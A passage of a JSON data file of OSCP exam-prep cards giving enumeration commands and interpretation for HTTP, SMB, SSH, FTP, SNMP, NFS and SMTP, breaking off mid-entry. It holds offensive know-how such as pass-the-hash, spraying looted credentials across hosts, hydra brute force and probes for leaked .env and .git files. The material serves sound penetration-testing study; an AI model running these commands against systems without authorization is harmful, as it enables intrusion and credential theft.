+    "explanation": "Restrict it to named protocols when the full sweep is more than you need"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
+    "explanation": "Credentialed run with the AD domain stated explicitly"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -H 'aad3b435:NTHASH'",
+    "explanation": "Pass-the-hash: test an NT hash across the protocols instead of a password",
+    "note": "Needs a hash you already own; the aad3b435 placeholder is the LM half and the NT half is what matters."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' --script cmds.sh",
+    "explanation": "Write the suggested next-step commands out as a runnable script"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' --reuse",
+    "explanation": "Spray a looted credential at the other hosts to find where it is reused",
+    "note": "Reaches hosts other than the target. Keep it strictly inside your exam scope, and mind lockout policies."
+   }
+  ],
+  "install": "nxc_plus is not a stock Kali package. Install it from https://github.com/SoulReap3r/nxc_plus."
+ },
+ {
+  "id": "v3-sa-3",
+  "phase": "Standalone: Service Enumeration",
+  "title": "HTTP/HTTPS enumeration (80, 443, 8080, etc.)",
+  "description": "Web services are the most common initial access vector on the OSCP. Check technologies, directories, virtual hosts, and page source. Always check both HTTP and HTTPS. Check EVERY port running HTTP.",
+  "commands": [
+   {
+    "cmd": "whatweb http://$IP",
+    "explanation": "Fingerprint first: server, framework, CMS and page title in one line, so you know what you are attacking"
+   },
+   {
+    "cmd": "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o scans/gobuster.txt -t 50",
+    "explanation": "Directory brute force with a medium wordlist. Start here, widen only if it comes back empty"
+   },
+   {
+    "cmd": "curl -s http://$IP/robots.txt; curl -s http://$IP/sitemap.xml; curl -s http://$IP/.git/HEAD; curl -s http://$IP/.env; curl -s http://$IP/wp-config.php.bak",
+    "explanation": "Five known info-leak paths in two seconds - robots.txt, sitemap, an exposed .git, .env and a backed-up wp-config"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "feroxbuster",
+    "url": "https://github.com/epi052/feroxbuster"
+   },
+   {
+    "label": "gobuster",
+    "url": "https://github.com/OJ/gobuster"
+   },
+   {
+    "label": "Nikto",
+    "url": "https://github.com/sullo/nikto"
+   },
+   {
+    "label": "WhatWeb",
+    "url": "https://github.com/urbanadventurer/WhatWeb"
+   },
+   {
+    "label": "EyeWitness",
+    "url": "https://github.com/RedSiege/EyeWitness"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Web App Attacks",
+    "url": "https://medium.com/@aaronashley466/oscp-notes-web-application-attacks-cheatsheet-61641090ee90"
+   }
+  ],
+  "kind": "check",
+  "objective": "Work out whether the web service on this port is a real application worth attacking, and find the paths and files it does not link to.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A web port identified in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Any hostname added to /etc/hosts first, or virtual-hosted content will be invisible"
+   }
+  ],
+  "expected": "whatweb prints one line per URL with the status code, page title and detected technologies such as Apache, PHP or WordPress. gobuster prints hits as they come, like /admin (Status: 301) [Size: 312], and ends with a progress summary. The info-leak sweep either returns nothing or dumps file contents straight to the terminal.",
+  "interpretation": "First decide what you are looking at. A default Apache, nginx or IIS welcome page means the interesting content is elsewhere - another port, another virtual host, or a path you have not found - whereas a login form, an upload page or a named product is the actual target and deserves your attention before any brute-force finishes. Status codes carry most of the information: 301 and 302 are real paths, usually a directory, and are worth following; 403 means the path exists but is denied, which is still a finding; 401 means authentication, so look for default credentials. The dangerous failure mode is a server that answers 200 to everything, which fills gobuster with hundreds of fake hits - if every result has the same size, the wordlist is telling you nothing and you need to filter or change approach. A redirect to a hostname that does not resolve means stop and fix /etc/hosts. Remember that an empty gobuster run is a genuine result for that wordlist only, and that the quick info-leak checks cost two seconds and occasionally hand you the whole box, so run them before the long scans rather than after.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A real application, a login panel, an upload point or a leaked file - carry it into the web attack cards"
+   },
+   {
+    "set": "done_none",
+    "when": "Server fingerprinted, wordlist finished, nothing but the default page and no leaked paths - record it and move to the next port or service"
+   },
+   {
+    "set": "review",
+    "when": "Every path returns the same status and size, or the site redirects to a name you have not resolved - fix that and rerun before trusting the result"
+   },
+   {
+    "set": "blocked",
+    "when": "Connection refused or TLS errors on every request - confirm the scheme and port, the service may be HTTPS or may have died"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mkdir -p scans && whatweb http://$IP | tee scans/whatweb.txt; gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,html,bak,conf -o scans/dirs.txt -t 50 --no-error",
+    "explanation": "Fingerprint plus a directory and file brute force with backup extensions, saved to scans/"
+   },
+   {
+    "cmd": "mkdir -p scans && gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x php,html,txt,bak,old,asp,aspx,jsp -o scans/gobuster-files.txt -t 50",
+    "explanation": "File brute force with extensions - the pass that catches hidden scripts and .bak copies"
+   },
+   {
+    "cmd": "mkdir -p scans && feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o scans/ferox.txt",
+    "explanation": "Recursive brute force, which follows directories it finds instead of stopping at the first level",
+    "note": "Recursion multiplies requests. Watch it does not run away on a site that answers 200 to everything."
+   },
+   {
+    "cmd": "curl -I http://$IP",
+    "explanation": "Response headers only - server, framework and any redirect, without fetching the body"
+   },
+   {
+    "cmd": "curl -s http://$IP/ | grep -iE 'href|src|action|comment|<!--'",
+    "explanation": "Read the page source for comments, hidden links and JavaScript files"
+   },
+   {
+    "cmd": "curl -s http://$IP/robots.txt",
+    "explanation": "robots.txt on its own, for paths the site deliberately hides"
+   },
+   {
+    "cmd": "curl -s http://$IP/sitemap.xml",
+    "explanation": "sitemap.xml on its own, for the application's structure"
+   },
+   {
+    "cmd": "mkdir -p scans && nikto -h http://$IP -o scans/nikto.txt",
+    "explanation": "Nikto's misconfiguration and known-issue checks",
+    "note": "Noisy and slow, and much of its output is informational rather than actionable. Run it in another terminal, do not read it first."
+   }
+  ],
+  "conditional": {
+   "when": "an HTTP or HTTPS service is listening on any port - repeat this card once per web port, not once per host"
+  },
+  "ports": [
+   "80",
+   "443",
+   "8080",
+   "8443"
+  ]
+ },
+ {
+  "id": "v3-sa-4",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SMB enumeration (139, 445)",
+  "description": "SMB is common on Windows and sometimes Linux. Check for null sessions, shares, users, and known vulnerabilities. Anonymous access to shares is a frequent win.",
+  "commands": [
+   {
+    "cmd": "smbclient -N -L //$IP",
+    "explanation": "Null-session share listing. The first thing to run against 445"
+   },
+   {
+    "cmd": "smbmap -H $IP -u '' -p ''",
+    "explanation": "The same listing with a permissions column, which tells you which shares are actually worth opening"
+   },
+   {
+    "cmd": "enum4linux-ng $IP -A",
+    "explanation": "Broad SMB and RPC enumeration in one pass - OS, users, groups, shares and password policy"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script smb-vuln* -p 445 $IP",
+    "explanation": "Version-based checks for the known SMB vulnerabilities, EternalBlue among them"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "enum4linux-ng",
+    "url": "https://github.com/cddmp/enum4linux-ng"
+   },
+   {
+    "label": "smbmap",
+    "url": "https://github.com/ShawnDEvans/smbmap"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "label": "SMB Enumeration for Pentesting",
+    "url": "https://arnavtripathy98.medium.com/smb-enumeration-for-penetration-testing-e782a328bf1b"
+   },
+   {
+    "label": "SMB Pentesting (Port 445)",
+    "url": "https://www.hackingarticles.in/smb-penetration-testing-port-445/"
+   },
+   {
+    "label": "A Little Guide to SMB Enumeration",
+    "url": "https://www.hackingarticles.in/a-little-guide-to-smb-enumeration/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this host hands out anything over SMB without a credential - shares, files, usernames or a password policy - and whether its SMB stack is a known-vulnerable one.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "SMB seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "A share table with Sharename, Type and Comment columns, or smbmap's version with a Permissions column reading NO ACCESS, READ ONLY or READ, WRITE. enum4linux-ng prints sectioned output for OS information, users, groups, shares and password policy. The vuln scripts print a block per script with a VULNERABLE or NOT VULNERABLE state, or nothing.",
+  "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A non-default share you can read or write, a user list, or a confirmed SMB vulnerability - pull the files or follow the vuln up"
+   },
+   {
+    "set": "done_none",
+    "when": "Null session was refused or returned only default shares, and the vuln scripts came back clean - SMB is COMPLETE until you hold a credential"
+   },
+   {
+    "set": "review",
+    "when": "Protocol negotiation errors, or scripts that could not determine a state - the service is untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "445 now reads filtered or the connection is refused - recheck the scan and the host state"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smbclient //$IP/ShareName -N",
+    "explanation": "Open one named share with a null session and browse it by hand",
+    "note": "ShareName is a placeholder - substitute a share from your listing."
+   },
+   {
+    "cmd": "smbmap -H $IP -u '' -p '' -r",
+    "explanation": "Recursive file listing across everything readable, so you see filenames without downloading"
+   },
+   {
+    "cmd": "smbclient //$IP/ShareName -N -c 'recurse;prompt;mget *'",
+    "explanation": "Download a whole share recursively in one command",
+    "note": "ShareName is a placeholder. Download into an empty directory and treat the files as untrusted."
+   },
+   {
+    "cmd": "mkdir -p scans && smbmap -H $IP -u '' -p '' -r 2>/dev/null | tee scans/smbmap.txt; smbclient -N -L //$IP 2>/dev/null | grep -i 'disk' | awk '{print $1}' | while read share; do echo \"=== $share ===\"; smbclient -N //$IP/$share -c 'recurse ON; prompt OFF; mget *' 2>/dev/null; done",
+    "explanation": "Enumerate, then recursively pull every accessible share in one pipeline",
+    "note": "Errors are redirected away in this pipeline, so a silent run can mean access denied rather than an empty share. Check the saved smbmap output."
+   },
+   {
+    "cmd": "nxc smb $IP --shares",
+    "explanation": "Share enumeration with access rights via NetExec"
+   },
+   {
+    "cmd": "nxc smb $IP --users",
+    "explanation": "User enumeration over SMB via NetExec"
+   },
+   {
+    "cmd": "nxc_plus -t $IP",
+    "explanation": "nxc_plus: the same SMB recon alongside every other protocol on the host",
+    "note": "Needs nxc_plus installed; see its own card."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password'",
+    "explanation": "nxc_plus with a credential - shares, users, password policy and secrets dumping where permitted",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 445 or 139 is open"
+  },
+  "ports": [
+   "445",
+   "139"
+  ]
+ },
+ {
+  "id": "v3-sa-5",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SSH enumeration (22)",
+  "description": "SSH itself is rarely exploitable on modern versions. Focus on banner grabbing for the OS version, then credential attacks if you find usernames. Check for exposed SSH keys on web directories.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason -sV -p 22 --script ssh-auth-methods,ssh2-enum-algos $IP",
+    "explanation": "The decider: which authentication methods the server offers, plus version and algorithm age"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether SSH is a way in at all on this box, which comes down to which authentication methods it will accept and whether you can get a username or a key.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "SSH seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "A username before any password attack - spraying without one wastes the clock"
+   }
+  ],
+  "expected": "An ssh-auth-methods block listing the methods offered, typically publickey and password, or publickey alone, plus the version string, for example OpenSSH 8.4p1 Debian 5+deb11u1, and a long list of key-exchange and cipher algorithms.",
+  "interpretation": "The deciding fact is whether password authentication is offered. If the server lists publickey only, there is nothing to spray and no amount of hydra will change that - park SSH and go find a key or a credential elsewhere, because on these boxes SSH is nearly always the destination you arrive at with something you found on the web service or in a share, not the front door. The OpenSSH version is worth recording and worth a searchsploit look, but treat the results sceptically: most hits against modern OpenSSH are username-enumeration or denial-of-service issues that give you no shell, and the distribution suffix in the banner often means a backported fix. Old key exchange and cipher algorithms are a real signal that the host is old overall, which matters more for your privesc expectations than for SSH itself. If you do find a private key, remember it must not be group or world readable or the client will refuse it outright, and a passphrase-protected key is a cracking job, not a dead end.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Password authentication offered and you hold a username, or you have found a usable private key - go and authenticate"
+   },
+   {
+    "set": "done_none",
+    "when": "Publickey only, or no username and no key - SSH is enumerated and parked, this is COMPLETE until something else hands you material"
+   },
+   {
+    "set": "review",
+    "when": "No banner or no auth-methods output - grab the banner by hand before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "Connection refused or reset on every attempt - the service is filtered or not actually SSH"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nc $IP 22",
+    "explanation": "Grab the banner straight off the socket - the exact version string for a searchsploit lookup"
+   },
+   {
+    "cmd": "ssh -v $IP 2>&1 | head -20",
+    "explanation": "Verbose client connect, which also shows the banner and the methods the client is offered"
+   },
+   {
+    "cmd": "ssh -i id_rsa user@$IP",
+    "explanation": "Use a private key you have found. The key file must not be readable by anyone else or the client refuses it"
+   },
+   {
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x txt,pub,key,bak | grep -i ssh",
+    "explanation": "Look through a web service on the same host for exposed key material such as id_rsa or authorized_keys",
+    "note": "This searches a web server, so it only makes sense if the host is also serving HTTP."
+   },
+   {
+    "cmd": "hydra -l <user> -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 4",
+    "explanation": "Password brute force over SSH, only ever with a username you already know",
+    "note": "Slow and loud. Keep the thread count low, and do not start it as an enumeration step - only with a real username and a reason."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' --protocols ssh",
+    "explanation": "nxc_plus: test SSH credentials alongside the other protocols",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 22 (or SSH on another port) is open"
+  },
+  "ports": [
+   "22"
+  ]
+ },
+ {
+  "id": "v3-sa-6",
+  "phase": "Standalone: Service Enumeration",
+  "title": "FTP enumeration (21)",
+  "description": "Check for anonymous login first — it's a common finding. Download everything accessible. Check for writable directories and version for known exploits.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script ftp-anon,ftp-bounce,ftp-vsftpd-backdoor,ftp-syst -p 21 $IP",
+    "explanation": "Fastest answer on anonymous access, plus system type and the known backdoor checks"
+   },
+   {
+    "cmd": "ftp $IP",
+    "explanation": "Interactive session - log in as anonymous with a blank or email password and look around"
+   },
+   {
+    "cmd": "wget -m ftp://anonymous:@$IP",
+    "explanation": "Mirror the whole anonymous tree locally so you can grep it properly"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this FTP server lets you in without a credential, what is readable, and whether anything is writable into a path that something else will execute or serve.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "FTP seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "The ftp-anon script prints Anonymous FTP login allowed (FTP code 230) followed by a directory listing, or reports that anonymous login is not allowed. An interactive session shows the banner, then either 230 Login successful or 530 Login incorrect. wget mirrors the tree into a directory named after the host.",
+  "interpretation": "Anonymous access is the thing you are testing for, and the script answers it faster than the interactive client. If it is allowed, mirror everything before browsing: configuration files, backups and scripts in an FTP root are a common source of the credential that unlocks the real service. The version banner matters here more than on most services, because some FTP daemons have genuinely exploitable history - if the banner names an old product and version, look it up. Two traps cost people files. The client's default transfer mode can corrupt binaries and archives, so switch to binary before pulling anything that is not text. And a writable directory is only useful if you know where it lands on the filesystem: uploading into an anonymous FTP root that nothing serves achieves nothing, whereas the same upload into a directory that the web server also serves is a shell. Test writability deliberately rather than assuming, and note that write permission can exist in a subdirectory while the root refuses you.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Anonymous login works, files retrieved, or a writable path identified - pull everything and read it"
+   },
+   {
+    "set": "done_none",
+    "when": "Anonymous login refused and the version has no known issue - FTP is COMPLETE until you hold a credential to retry with"
+   },
+   {
+    "set": "review",
+    "when": "Login succeeds but the listing is empty, or transfers fail - retry in binary mode and check subdirectories before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "Connection refused, or the session hangs after the banner - the service may be filtered or need passive mode"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -s ftp://anonymous:@$IP/ --list-only",
+    "explanation": "Non-interactive listing of the FTP root through curl"
+   },
+   {
+    "cmd": "put test.txt",
+    "explanation": "Inside the session: try to upload a file to find out whether the directory is writable",
+    "note": "Run inside an open FTP session, not in your shell. A writable directory only helps if you know what reads or serves it."
+   },
+   {
+    "cmd": "binary",
+    "explanation": "Inside the session: switch to binary mode before pulling executables or archives",
+    "note": "Run inside an open FTP session. Forgetting this corrupts every binary you download."
+   },
+   {
+    "cmd": "find . -name '*.txt' -o -name '*.conf' -o -name '*.bak' -o -name '*.zip' 2>/dev/null",
+    "explanation": "After downloading: sweep the retrieved files for the types that usually hold credentials",
+    "note": "Run this against your local copy of the files, after mirroring."
+   },
+   {
+    "cmd": "nxc_plus -t $IP --protocols ftp",
+    "explanation": "nxc_plus: test FTP anonymous access and any credentials you hold",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 21 is open, or an FTP banner appears on another port"
+  },
+  "ports": [
+   "21"
+  ]
+ },
+ {
+  "id": "v3-sa-7",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SNMP enumeration (161 UDP)",
+  "description": "SNMP with default community strings leaks enormous info: running processes, installed software, network config, sometimes credentials. Often overlooked — check your UDP scan.",
+  "commands": [
+   {
+    "cmd": "snmpwalk -v2c -c public $IP",
+    "explanation": "Walk the whole tree with the default community string. Save or page the output, it is long"
+   },
+   {
+    "cmd": "snmp-check $IP -c public",
+    "explanation": "The same information organised into readable sections - usually the faster read of the two"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "onesixtyone",
+    "url": "https://github.com/trailofbits/onesixtyone"
+   },
+   {
+    "label": "snmp-check (metasploit)",
+    "url": "https://github.com/rapid7/metasploit-framework"
+   }
+  ],
+  "guides": [
+   {
+    "label": "SNMP Lab Setup & Pentesting",
+    "url": "https://www.hackingarticles.in/snmp-lab-setup-and-penetration-testing/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this host answers SNMP with a default community string, and if so, harvest the process, software, user and configuration detail it will hand over without authentication.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A UDP scan run, or at least attempted, against 161",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "A long stream of OID = value lines, for example iso.3.6.1.2.1.1.1.0 = STRING: \"Hardware: Intel64 ... Windows Version 6.1\". snmp-check prints the same material organised into sections - system information, network interfaces, routing, processes, installed software and sometimes local users.",
+  "interpretation": "The result you must read carefully is silence. snmpwalk simply timing out does not distinguish between the port being closed, the port being filtered, and your community string being wrong, because UDP returns no error - this is the single most common false negative in service enumeration and the reason SNMP gets missed. Before writing it off, brute the community string, and remember public is the usual read-only default but not the only one. A host running SNMPv3 will not answer a v2c query at all, which again looks identical to nothing being there. When it does answer, this is one of the richest unauthenticated sources on the box: the process list tells you what is running that you cannot see from outside, the installed software list dates the system for privilege escalation, and command lines in the process table have been known to contain passwords in plain sight. The full walk is long, so page it or save it rather than scrolling.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SNMP answered - harvest processes, software, users and anything credential-shaped, and record the community string"
+   },
+   {
+    "set": "done_none",
+    "when": "Community strings brute-forced and the port genuinely closed or SNMPv3-only - COMPLETE, but say so explicitly rather than leaving it untested"
+   },
+   {
+    "set": "review",
+    "when": "Timeouts only, with no community-string brute attempted - this is untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "Host unreachable over UDP altogether - check the VPN before blaming SNMP"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP",
+    "explanation": "Brute the community string. Run this before concluding SNMP is absent, because a wrong string looks exactly like a closed port"
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2",
+    "explanation": "Just the running-process table - what is listening and running that you cannot see from outside",
+    "note": "These OID branches are only populated on some SNMP implementations, so an empty answer here is not proof the host has no such data."
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.6.3.1.2",
+    "explanation": "Just the installed-software list, which dates the system for privilege escalation"
+   },
+   {
+    "cmd": "snmpwalk -v2c -c public $IP 1.3.6.1.4.1.77.1.2.25",
+    "explanation": "Just the Windows user list, where that branch is populated",
+    "note": "Windows-specific branch. Empty on Linux hosts by design."
+   }
+  ],
+  "conditional": {
+   "when": "UDP 161 is open or open|filtered in your UDP scan - and because UDP gives no clean negative, it is worth one attempt even if the scan is ambiguous"
+  },
+  "ports": [
+   "161"
+  ]
+ },
+ {
+  "id": "v3-sa-8",
+  "phase": "Standalone: Service Enumeration",
+  "title": "NFS enumeration (2049)",
+  "description": "NFS shares with open exports can give you file access or allow UID spoofing for privilege escalation.",
+  "commands": [
+   {
+    "cmd": "showmount -e $IP",
+    "explanation": "List the exports and, just as important, which hosts each one is exported to"
+   },
+   {
+    "cmd": "mkdir /tmp/nfs && sudo mount -t nfs $IP:/sharename /tmp/nfs",
+    "explanation": "Mount a listed export locally and read it. The path must match showmount exactly"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish which filesystems this host exports over NFS, who it exports them to, and whether the export is configured in a way that hands you files or a root path.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "NFS or portmapper seen in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Root on your Kali box, which mounting requires",
+    "need": "target"
+   }
+  ],
+  "expected": "showmount prints an Export list for the host, lines like /home 10.0.0.0/8 or /srv/share *. A successful mount is silent and the files simply appear under your mount point.",
+  "interpretation": "Read the right-hand column, not just the path. An export restricted to a specific host or network will refuse your mount even though showmount cheerfully lists it, so a listing is not access. An asterisk means anyone, and that is the finding. If showmount reports that the RPC program is not registered, NFS is not actually running behind that port and you should stop there. The export path must be typed exactly as showmount gives it - mounting a parent directory fails and looks like a permissions problem. The configuration worth hunting for is an export that does not remap root, because then a file you create as root locally is owned by root on the target, which is a straightforward route to privilege escalation once you have any foothold; the mirror image is an export that does remap root, where you need to match the owning numeric UID locally instead. Note that mounting leaves state on your own machine and on the server, and that a stale mount after a box revert will hang your shell until it is cleared.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "An export you could mount and read, or one whose options allow UID or root manipulation - work it"
+   },
+   {
+    "set": "done_none",
+    "when": "Exports listed but all restricted to other hosts, or no exports at all - COMPLETE, nothing here"
+   },
+   {
+    "set": "review",
+    "when": "Export listed but the mount fails - confirm the exact path and try the nolock variant before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "RPC program not registered, or the mount hangs - NFS is not serving, move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo mount -o nolock -t nfs $IP:/share /tmp/nfs",
+    "explanation": "Mount without locking, which some older NFS servers need",
+    "note": "Try this when the plain mount hangs or is refused rather than concluding the export is inaccessible."
+   },
+   {
+    "cmd": "nmap -Pn --reason --script nfs-ls,nfs-showmount -p 2049 $IP",
+    "explanation": "NSE equivalents - list exports and, where permitted, their contents without mounting"
+   },
+   {
+    "cmd": "nxc_plus -t $IP --protocols nfs",
+    "explanation": "nxc_plus: enumerate exports and test access alongside other protocols",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 2049 is open, or 111 shows an NFS program registered"
+  },
+  "ports": [
+   "2049"
+  ]
+ },
+ {
+  "id": "v3-sa-9",
+  "phase": "Standalone: Service Enumeration",
+  "title": "SMTP enumeration (25)",
+  "description": "SMTP can reveal valid usernames via VRFY and EXPN commands. Useful for building a user list for password attacks.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script smtp-enum-users,smtp-commands,smtp-open-relay -p 25 $IP",
+    "explanation": "What the server advertises, whether user enumeration works at all, and whether it relays"
+   },
+   {
+    "cmd": "smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/Names/names.txt -t $IP",
+    "explanation": "VRFY-based username enumeration. Sanity-check the result with an obviously fake name"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "smtp-user-enum",
+    "url": "https://github.com/pentestmonkey/smtp-user-enum"
+   },
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   }
+  ],
+  "guides": [
+   {
+    "label": "4 Ways to SMTP Enumeration",
+    "url": "https://www.hackingarticles.in/4-ways-smtp-enumeration/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get a list of usernames that genuinely exist on this host, by making the mail server tell you which recipients it recognises.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "SMTP seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "smtp-commands lists the verbs the server advertises in its EHLO response. smtp-enum-users either names accounts it confirmed or reports that the method was refused. smtp-user-enum prints one line per candidate, with existing accounts marked as existing and the rest as not, and a count at the end.",
+  "interpretation": "Everything here depends on whether the server distinguishes real recipients from imaginary ones, and most modern ones do not. If VRFY is disabled you will see a 502 refusal - that is a complete answer for that method, so switch to the RCPT approach rather than retrying. The trap is the 252 response: it means the server will accept the address but refuses to confirm it exists, and because it answers 252 to everything, an enumeration run against it reports every single name as valid. If your output marks the whole wordlist as existing, you have found a server that cannot be enumerated, not a host with ten thousand users. Check that result against two obviously fake names before you build a password list from it. A confirmed username list is worth real time here, because usernames are what unlock SSH, SMB and web logins elsewhere on the box; an open relay, by contrast, is a reportable finding that rarely leads anywhere on an exam machine. Keep the wordlist small - a names list of thousands of entries against one mail server is minutes you will want back.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Confirmed usernames obtained and sanity-checked against a fake name - save them for credential attacks"
+   },
+   {
+    "set": "done_none",
+    "when": "VRFY and RCPT both refused or non-discriminating - SMTP cannot be enumerated here, this is COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "Every name reports as valid, or every name reports as invalid - the method is not discriminating, verify with a known-bad and a known-good name"
+   },
+   {
+    "set": "blocked",
+    "when": "Connection refused or the server drops you after the banner - note it and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smtp-user-enum -M RCPT -U /usr/share/seclists/Usernames/Names/names.txt -t $IP",
+    "explanation": "RCPT TO enumeration, which is what you switch to when VRFY is disabled",
+    "note": "Slower than VRFY because each test is a partial message transaction. Keep the wordlist short."
+   },
+   {
+    "cmd": "telnet $IP 25",
+    "explanation": "Manual session - the quickest way to see with your own eyes how the server answers a real versus a fake name"
+   },
+   {
